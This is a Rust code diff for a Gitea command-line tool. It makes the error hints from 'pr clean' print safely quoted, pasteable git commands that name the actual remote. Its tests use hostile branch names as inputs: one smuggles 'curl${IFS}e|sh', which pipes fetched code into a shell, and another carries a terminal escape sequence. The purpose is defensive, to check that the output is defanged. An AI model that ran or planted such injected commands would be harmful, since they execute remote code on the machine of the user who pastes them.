@@ -117,7 +117,7 @@ async fn tidy(
     };
     match &pruned {
         None => {}
-        Some(Pruned::Kept { branch, why }) => return Err(kept(branch, why, n.get())),
+        Some(Pruned::Kept { branch, why }) => return Err(kept(branch, why, n.get(), remote)),
         Some(Pruned::NothingLocal) => support::note(
             term,
             &format!(
@@ -231,7 +231,7 @@ fn fork_slug(found: &common::Found) -> Option<RepoSlug> {
 }
 
 /// Why the local branch was kept, as the error `pr clean` exits with.
-fn kept(branch: &str, why: &KeptBecause, n: i64) -> Error {
+fn kept(branch: &str, why: &KeptBecause, n: i64, remote: Option<&str>) -> Error {
     let delete = defang_line(&support::git_hint(&["branch", "-D", branch]));
     let branch = defang_line(branch);
     let (state, message) = match why {
@@ -246,7 +246,12 @@ fn kept(branch: &str, why: &KeptBecause, n: i64) -> Error {
             "cannot be compared",
             format!(
                 "could not fetch #{n}'s head commit to compare {branch} with, so nothing was \
-                 deleted; fetch it with `git fetch <remote> refs/pull/{n}/head` and run again"
+                 deleted; fetch it with `{}` and run again",
+                defang_line(&support::git_hint(&[
+                    "fetch",
+                    remote.unwrap_or("REMOTE"),
+                    &format!("refs/pull/{n}/head"),
+                ]))
             ),
         ),
         KeptBecause::CheckedOutElsewhere(path) => (
@@ -476,9 +481,25 @@ mod tests {
         let render = |e: &Error| {
             gitea_core::error::render::render(e, gitea_core::error::render::Color::Never)
         };
-        let said = render(&kept(evil, &KeptBecause::Unpushed, 7));
+        let said = render(&kept(evil, &KeptBecause::Unpushed, 7, Some("origin")));
         assert!(said.contains("git branch -D 'x;curl${IFS}e|sh'"), "{said}");
         assert!(!said.contains("-D x;"), "{said}");
+    }
+
+    /// Bug this prevents: `git fetch <remote> refs/pull/7/head` in the hint for a head that
+    /// could not be fetched, which a shell reads as a redirect from a file named `remote`. The
+    /// remote is the one gea fetched from; with none, a bare word stands for it.
+    #[test]
+    fn an_unavailable_heads_fetch_hint_names_the_remote() {
+        let render = |e: &Error| {
+            gitea_core::error::render::render(e, gitea_core::error::render::Color::Never)
+        };
+        let said = render(&kept("topic", &KeptBecause::HeadUnavailable, 7, Some("up")));
+        assert!(said.contains("`git fetch up refs/pull/7/head`"), "{said}");
+        testing::assert_pasteable(&said);
+        let said = render(&kept("topic", &KeptBecause::HeadUnavailable, 7, None));
+        assert!(said.contains("`git fetch REMOTE refs/pull/7/head`"), "{said}");
+        testing::assert_pasteable(&said);
     }
 
     /// Bug this prevents: on the merged branch, with the base checked out in another worktree,
@@ -742,9 +763,10 @@ mod tests {
         let said = gitea_core::error::render::render(&err, gitea_core::error::render::Color::Never);
         assert!(said.contains("#8 (based on it), #10 (its head) use it"), "{said}");
         assert!(
-            said.contains("--base <branch> --host git.example.com -R o/r`"),
-            "the retarget command reaches this repository: {said}"
+            said.contains("`gea pr edit 8 --base BASE --host git.example.com -R o/r`"),
+            "the retarget command names #8 and reaches this repository: {said}"
         );
+        testing::assert_pasteable(&said);
         assert!(said.contains("merge or close the ones whose head it is"), "{said}");
         for other in ["#9", "#11", "#7"] {
             assert!(!said.contains(other), "{other} does not use it: {said}");
@@ -872,7 +894,7 @@ mod tests {
     /// A branch name is the author's text: an escape sequence in it reaches the error defanged.
     #[test]
     fn hostile_branch_names_are_defanged() {
-        let err = kept("x\u{1b}]0;pwn\u{7}", &KeptBecause::Unpushed, 7);
+        let err = kept("x\u{1b}]0;pwn\u{7}", &KeptBecause::Unpushed, 7, None);
         let said = gitea_core::error::render::render(&err, gitea_core::error::render::Color::Never);
         assert!(!said.contains('\u{1b}'), "{said:?}");
     }
